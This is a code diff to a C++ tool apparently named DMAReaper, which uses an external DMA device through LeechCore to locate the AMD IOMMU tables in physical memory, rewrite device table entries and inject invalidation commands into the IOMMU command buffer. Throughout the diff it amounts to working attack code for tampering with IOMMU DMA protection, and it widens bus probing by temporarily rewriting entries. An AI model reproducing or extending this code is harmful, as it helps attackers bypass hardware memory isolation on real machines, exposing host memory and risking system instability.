@@ -372,7 +372,17 @@ uint64_t DMAReaper::ScanForIvrsTable(int maxAttempts) {
     LogVerbose("[*] Scanning memory for IVRS table...\n");
     m_seenCandidates.clear();
 
+    uint64_t totalRange = m_config.maxAddr - m_config.minAddr;
+    uint64_t lastProgressMB = 0;
+
     for (uint64_t baseAddr = m_config.minAddr; baseAddr < m_config.maxAddr; baseAddr += PAGE_SIZE * BATCH_SIZE) {
+        // Log progress every 256MB
+        uint64_t currentMB = (baseAddr - m_config.minAddr) / (1024 * 1024);
+        if (currentMB >= lastProgressMB + 256) {
+            lastProgressMB = currentMB;
+            LogUI("[*] Scanning: %llu MB / %llu MB\n", currentMB, totalRange / (1024 * 1024));
+        }
+
         std::vector<uint64_t> batchAddrs;
         for (uint32_t i = 0; i < BATCH_SIZE; i++) {
             uint64_t addr = baseAddr + i * PAGE_SIZE;
@@ -513,6 +523,126 @@ bool DMAReaper::ReadDeviceTableEntry(uint64_t deviceTableBase, uint16_t deviceId
 bool DMAReaper::WriteDeviceTableEntry(uint64_t deviceTableBase, uint16_t deviceId, const AMD_DEVICE_TABLE_ENTRY& dte) {
     uint64_t dteAddr = deviceTableBase + (deviceId * sizeof(AMD_DEVICE_TABLE_ENTRY));
     return WriteBytes(dteAddr, sizeof(AMD_DEVICE_TABLE_ENTRY), (const uint8_t*)&dte);
+}
+
+bool DMAReaper::InvalidateDeviceTableEntry(uint64_t mmioBase, uint16_t deviceId) {
+    // Issue INVALIDATE_DEVTAB_ENTRY command to force IOMMU to re-read DTE from memory
+    // This is necessary because IOMMU may cache DTE entries
+    //
+    // Per AMD IOMMU Spec, INVALIDATE_DEVTAB_ENTRY command format (16 bytes / 128 bits):
+    //   Dword +00: bits [15:0] = DeviceID, rest reserved
+    //   Dword +04: bits [31:28] = Command type (0x02), rest reserved
+    //   Dword +08: reserved
+    //   Dword +0C: reserved
+
+    LogVerbose("[*] Issuing INVALIDATE_DEVTAB_ENTRY for DeviceID 0x%04X...\n", deviceId);
+
+    // Read Command Buffer Base Address Register (MMIO offset 0x0008, 64-bit)
+    // Per spec: bits [51:12] = ComBase (4KB aligned), bits [59:56] = ComLen
+    uint64_t cmdBufReg = ReadU64(mmioBase + AMD_IOMMU_MMIO::CMD_BUF_BASE_LOW);
+    uint64_t cmdBufBase = cmdBufReg & 0x000FFFFFFFFFF000ULL;  // bits [51:12]
+    uint32_t comLen = (uint32_t)((cmdBufReg >> 56) & 0x0F);   // bits [59:56]
+
+    // Validate ComLen: per spec, values 0-7 are reserved, valid range is 8-15
+    // ComLen=8 -> 256 entries (4KB), ComLen=15 -> 32768 entries (512KB)
+    if (comLen < 8) {
+        LogVerbose("[-] Invalid ComLen=%u (reserved value, must be 8-15)\n", comLen);
+        return false;
+    }
+
+    // Entry count = 2^ComLen, each entry is 16 bytes
+    uint64_t entryCount = 1ULL << comLen;
+    uint64_t cmdBufLen = entryCount * 16;  // bytes
+
+    LogVerbose("    Command Buffer Base: 0x%016llX, ComLen=%u, Entries=%llu, Size=0x%llX bytes\n",
+               cmdBufBase, comLen, entryCount, cmdBufLen);
+
+    if (cmdBufBase == 0) {
+        LogVerbose("[-] Command buffer not configured\n");
+        return false;
+    }
+
+    // Read current head and tail pointers
+    // Bits [18:4] contain offset from base (16-byte aligned)
+    uint64_t headReg = ReadU64(mmioBase + AMD_IOMMU_MMIO::CMD_BUF_HEAD);
+    uint64_t tailReg = ReadU64(mmioBase + AMD_IOMMU_MMIO::CMD_BUF_TAIL);
+    uint64_t headOffset = headReg & 0x7FFF0ULL;
+    uint64_t tailOffset = tailReg & 0x7FFF0ULL;
+
+    LogVerbose("    Head Offset: 0x%llX, Tail Offset: 0x%llX\n", headOffset, tailOffset);
+
+    // Validate head/tail offsets are within buffer bounds
+    // Per spec: if head/tail is outside ComLen range, behavior is undefined
+    if (headOffset >= cmdBufLen || tailOffset >= cmdBufLen) {
+        LogVerbose("[-] Invalid head/tail offset (outside buffer bounds)\n");
+        return false;
+    }
+
+    // Calculate new tail after adding command
+    uint64_t newTailOffset = tailOffset + 16;
+    if (newTailOffset >= cmdBufLen) {
+        newTailOffset = 0;  // Wrap around
+    }
+
+    // Check for buffer overrun: new tail must not equal head (would mean buffer full)
+    // Per spec: advancing tail equal to or beyond head -> undefined behavior
+    if (newTailOffset == headOffset) {
+        LogVerbose("[-] Command buffer full, cannot add command\n");
+        return false;
+    }
+
+    // Build INVALIDATE_DEVTAB_ENTRY command (16 bytes)
+    // Dword +00: bits [15:0] = DeviceID
+    // Dword +04: bits [31:28] = opcode (0x02)
+    uint32_t cmd0 = (uint32_t)deviceId;          // +00: DeviceID in bits [15:0]
+    uint32_t cmd1 = (0x02u << 28);               // +04: opcode in bits [31:28]
+    uint32_t cmd2 = 0;                           // +08: reserved
+    uint32_t cmd3 = 0;                           // +0C: reserved
+
+    // Write command at current tail position (in system memory via DMA)
+    uint64_t cmdAddr = cmdBufBase + tailOffset;
+    if (!WriteU32(cmdAddr + 0, cmd0) ||
+        !WriteU32(cmdAddr + 4, cmd1) ||
+        !WriteU32(cmdAddr + 8, cmd2) ||
+        !WriteU32(cmdAddr + 12, cmd3)) {
+        LogVerbose("[-] Failed to write command at 0x%016llX\n", cmdAddr);
+        return false;
+    }
+
+    LogVerbose("    Command written at: 0x%016llX (cmd0=0x%08X, cmd1=0x%08X)\n", cmdAddr, cmd0, cmd1);
+
+    // Memory barrier: ensure command buffer writes are globally visible before tail update
+    // DMA writes are serialized through LeechCore, but add explicit barrier for correctness
+    MemoryBarrier();
+
+    // Update tail pointer (MMIO write) to signal IOMMU to process the command
+    uint64_t newTailReg = newTailOffset & 0x7FFF0ULL;
+    if (!WriteU64(mmioBase + AMD_IOMMU_MMIO::CMD_BUF_TAIL, newTailReg)) {
+        LogVerbose("[-] Failed to update tail pointer\n");
+        return false;
+    }
+
+    LogVerbose("    New Tail Offset: 0x%llX\n", newTailOffset);
+
+    // Wait for command to be fetched by polling head pointer
+    // Note: head==tail means command was fetched/validated, not necessarily fully executed
+    // For guaranteed completion semantics, should use COMPLETION_WAIT command
+    int timeout = 100;  // 100ms max wait
+    while (timeout > 0) {
+        headReg = ReadU64(mmioBase + AMD_IOMMU_MMIO::CMD_BUF_HEAD);
+        headOffset = headReg & 0x7FFF0ULL;
+
+        if (headOffset == newTailOffset) {
+            LogVerbose("[+] Command fetched (head=tail=0x%llX)\n", headOffset);
+            return true;
+        }
+
+        Sleep(1);
+        timeout--;
+    }
+
+    LogVerbose("[!] Timeout waiting for command fetch\n");
+    return true;  // Command was submitted
 }
 
 //=============================================================================
@@ -1070,12 +1200,12 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
     LogVerbose("[+] DMA read verified\n\n");
 
     //-------------------------------------------------------------------------
-    // Phase 1: Quick scan (Bus 1-15, Dev 0)
+    // Scan all buses (Bus 1-255, Dev 0)
     //-------------------------------------------------------------------------
-    LogVerbose("Phase 1: Quick scan (Bus 1-15, Dev 0)\n");
+    LogVerbose("Scanning Bus 1-255, Dev 0...\n");
     LogVerbose("----------------------------------------\n");
 
-    for (int bus = 1; bus <= 15; bus++) {
+    for (int bus = 1; bus <= 255; bus++) {
         uint16_t deviceId = (uint16_t)(bus << 8);
 
         LogVerbose("[*] Testing Bus %d...", bus);
@@ -1086,6 +1216,10 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
             LogVerbose(" skip (read failed)\n");
             continue;
         }
+
+        // Log original DTE for debugging (show for buses 30-40 or if V bit is set)
+        bool origV = (originalDte.qword0 & DTE_V) != 0;
+        LogVerbose(" [DTE: V=%d, q0=0x%llX]", origV ? 1 : 0, originalDte.qword0);
 
         // Block DMA by creating valid DTE with no permissions (per AMD IOMMU spec)
         // V=1, TV=1, Mode=000 (passthrough), IR=0, IW=0 (no read/write permissions)
@@ -1152,76 +1286,6 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
             // Strange: wasn't our device but restore broke something
             LogVerbose(" no (restore issue: flag=%d, dma=%d)\n", restoreOk, canReadAfterRestore);
         } else {
-            LogVerbose(" no\n");
-        }
-    }
-
-    //-------------------------------------------------------------------------
-    // Phase 2: Extended scan (Bus 1-31, all devices)
-    //-------------------------------------------------------------------------
-    LogVerbose("\nPhase 2: Extended scan (Bus 1-31, Dev 0-31)\n");
-    LogVerbose("--------------------------------------------\n");
-
-    for (int bus = 1; bus <= 31; bus++) {
-        for (int dev = 0; dev <= 31; dev++) {
-            if (bus <= 15 && dev == 0) continue;  // Already tested
-
-            uint16_t deviceId = (uint16_t)((bus << 8) | (dev << 3));
-
-            LogVerbose("[*] Testing %02d:%02d...", bus, dev);
-
-            // Read original DTE
-            AMD_DEVICE_TABLE_ENTRY originalDte;
-            if (!ReadDeviceTableEntry(deviceTableBase, deviceId, originalDte)) {
-                LogVerbose(" skip\n");
-                continue;
-            }
-
-            // Block DMA by creating valid DTE with no permissions (per AMD IOMMU spec)
-            AMD_DEVICE_TABLE_ENTRY disabledDte;
-            disabledDte.qword0 = DTE_V | DTE_TV;  // Valid entry with Mode=000, no permissions
-            disabledDte.qword1 = originalDte.qword1;  // Preserve domain/IOTLB settings
-            disabledDte.qword2 = originalDte.qword2;  // Preserve interrupt remapping
-            disabledDte.qword3 = 0;
-
-            if (!WriteDeviceTableEntry(deviceTableBase, deviceId, disabledDte)) {
-                LogVerbose(" skip\n");
-                continue;
-            }
-
-            Sleep(50);  // Wait for IOMMU to process DTE change
-
-            // Test if DMA still works
-            bool canReadAfterInvalidate = ReadBytes(TEST_ADDR, sizeof(testData), testData);
-
-            // Restore original DTE
-            WriteDeviceTableEntry(deviceTableBase, deviceId, originalDte);
-            Sleep(50);  // Wait for IOMMU to process DTE restore
-
-            // Verify restore by reading back V flag
-            AMD_DEVICE_TABLE_ENTRY restoredDte;
-            bool restoreOk = ReadDeviceTableEntry(deviceTableBase, deviceId, restoredDte) &&
-                             (restoredDte.qword0 & DTE_V) == (originalDte.qword0 & DTE_V);
-            bool canReadAfterRestore = ReadBytes(TEST_ADDR, sizeof(testData), testData);
-
-            if (!canReadAfterInvalidate) {
-                if (restoreOk && canReadAfterRestore) {
-                    LogVerbose(" FOUND! (restore OK)\n\n");
-                } else {
-                    LogVerbose(" FOUND! (restore failed - reboot needed)\n\n");
-                }
-                LogVerbose("[+] DMA Device: Bus %d, Dev %d, Func 0 (ID: 0x%04X)\n", bus, dev, deviceId);
-
-                if (result) {
-                    result->found = true;
-                    result->deviceId = deviceId;
-                    result->bus = (uint8_t)bus;
-                    result->device = (uint8_t)dev;
-                    result->function = 0;
-                }
-                return true;
-            }
-
             LogVerbose(" no\n");
         }
     }
